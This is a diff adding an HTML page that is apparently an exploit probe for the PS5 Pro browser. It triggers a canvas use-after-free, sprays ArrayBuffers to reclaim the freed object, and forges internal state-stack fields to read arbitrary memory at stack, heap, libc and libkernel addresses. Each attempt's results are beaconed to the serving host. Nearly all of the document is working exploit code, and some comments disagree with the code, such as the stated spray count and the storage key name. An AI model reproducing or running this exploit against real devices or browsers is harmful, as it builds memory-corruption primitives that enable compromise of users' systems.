@@ -1,0 +1,133 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4M stateStack oracle LITE — stack-first</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4M: forged stateStack oracle LITE — stack-first, spray 80, single-field (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4M: f4l LITE. Stack-first targets (FreeBSD thread stack 0x7FFF_FFFxxxxx
+  is almost always mapped -> first target should HIT if read-path works).
+  Spray 80 (f3-proven reclaim count), single-field lineWidth read, flush 30.
+  Rules out OOM: if stack target (definitely mapped) still crashes, the
+  forged-m_stateStack read-path is broken on PS5 Pro -> pivot to same-type.
+
+  Same oracle as f4l (devravik V650): AB(768) reclaim + forge m_buffer@+112
+  = TARGET-48, m_capacity@+120=1, m_size@+124=1 -> lineWidth reads 8B at TARGET.
+  localStorage 'f4m_attempt' tracks crash-respawn cycle.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 20; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4M-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+var _b8 = new ArrayBuffer(8), _f64 = new Float64Array(_b8), _u32 = new Uint32Array(_b8);
+var _bu; try { _bu = new BigUint64Array(_b8); } catch (e) {}
+function f2h(v) {
+  _f64[0] = v;
+  if (_bu) return '0x' + _bu[0].toString(16);
+  return '0x' + ('00000000' + _u32[1].toString(16)).slice(-8) + ('00000000' + _u32[0].toString(16)).slice(-8);
+}
+
+/* STACK-FIRST: FreeBSD thread stack, then heap, then code bases */
+var TARGETS = [
+  [0x00007FFF, 0xFFFFC000, 'stack-8k'],
+  [0x00007FFF, 0xFFFF8000, 'stack-32k'],
+  [0x00007FFF, 0xFFFF0000, 'stack-64k'],
+  [0x00007FFF, 0xFFFE0000, 'stack-128k'],
+  [0x00007FFF, 0xFFFC0000, 'stack-256k'],
+  [0x00007FFF, 0xFFF80000, 'stack-512k'],
+  [0x00007FFF, 0xFFF00000, 'stack-1M'],
+  [0x00000003, 0x10000000, 'heap-13G'],
+  [0x00000003, 0x14000000, 'heap-13.25G'],
+  [0x00000000, 0x60388000, 'eboot-1.5G'],
+  [0x00000000, 0xCA700000, 'libc-3.4G'],
+  [0x00000008, 0x19B40000, 'libkernel-35G'],
+  [0x00000000, 0x00400000, 'exe-4M'],
+  [0x00000000, 0x10000000, 'exe-256M'],
+  [0x00000002, 0x00000000, 'pie-8G'],
+  [0x00000001, 0x00000000, 'mmap-4G'],
+];
+var MAX = TARGETS.length;
+var attempt = 0;
+try { attempt = parseInt(localStorage.getItem('f4n_attempt')) || 0; } catch (e) {}
+bk('BOOT', 'attempt=' + attempt + '/' + MAX);
+say('Attempt ' + attempt + '/' + MAX);
+
+if (attempt >= MAX) {
+bk('EXHAUSTED', 'all-' + MAX + '-crashed');
+say('All ' + MAX + ' targets crashed — read-path likely OOM on Pro, pivot needed');
+} else {
+var tgt = TARGETS[attempt];
+var tgtHi = tgt[0], tgtLo = tgt[1], tgtDesc = tgt[2];
+var tgtAddr = (BigInt(tgtHi) << 32n) | BigInt(tgtLo);
+var tgtHex = '0x' + tgtAddr.toString(16);
+bk('TGT', 'n=' + attempt + '|' + tgtHex + '|' + tgtDesc);
+say('Target ' + attempt + ': ' + tgtHex + ' (' + tgtDesc + ')');
+try { localStorage.setItem('f4n_attempt', String(attempt + 1)); } catch (e) {}
+
+/* UAF trigger */
+var canvas = document.createElement('canvas');
+canvas.width = 1; canvas.height = 1;
+var innerCtx = null;
+var opts = {};
+Object.defineProperty(opts, 'alpha', {
+  get: function () { innerCtx = canvas.getContext('2d'); return true; }
+});
+canvas.getContext('bitmaprenderer', opts);
+if (!innerCtx) { bk('FAIL', 'no-inner'); }
+else {
+  bk('UAF', 'inner=OK');
+
+  /* AB(768) spray 500 — f4k-proven reclaim count */
+  var SPRAY_N = 500;
+  var abs = [], dvs = [];
+  for (var s = 0; s < SPRAY_N; s++) {
+    var ab = new ArrayBuffer(768);
+    abs.push(ab); dvs.push(new DataView(ab));
+  }
+  bk('SPRAY', 'n=' + SPRAY_N);
+
+  /* forge m_buffer = TARGET-48 -> lineWidth reads at TARGET */
+  var bufAddr = tgtAddr - 48n;
+  var bufLo = Number(bufAddr & 0xFFFFFFFFn);
+  var bufHi = Number((bufAddr >> 32n) & 0xFFFFFFFFn);
+  for (var w = 0; w < dvs.length; w++) {
+    dvs[w].setUint32(112, bufLo, true);
+    dvs[w].setUint32(116, bufHi, true);
+    dvs[w].setUint32(120, 1, true);
+    dvs[w].setUint32(124, 1, true);
+  }
+
+  /* SINGLE-FIELD read */
+  var rLW = 0;
+  try {
+    rLW = innerCtx.lineWidth;
+  } catch (e) { bk('READ-ERR', e.message); }
+
+  innerCtx = null;
+  for (var c = 0; c < dvs.length; c++) {
+    dvs[c].setFloat64(112, 0, true);
+    dvs[c].setUint32(120, 0, true);
+    dvs[c].setUint32(124, 0, true);
+  }
+
+  bk('HIT', 'addr=' + tgtHex + '|' + tgtDesc + '|lw=' + f2h(rLW));
+  say('HIT! ' + tgtHex + ' (' + tgtDesc + ') lw=' + f2h(rLW));
+  try {
+    localStorage.setItem('f4n_hit', 'n=' + attempt + '|addr=' + tgtHex + '|lw=' + f2h(rLW));
+  } catch (e) {}
+  if (rLW === 0) bk('ZERO-HIT', 'mapped-but-zero|addr=' + tgtHex);
+}
+bk('DONE', 'attempt=' + attempt);
+}
+</script>
+</body>
+</html>
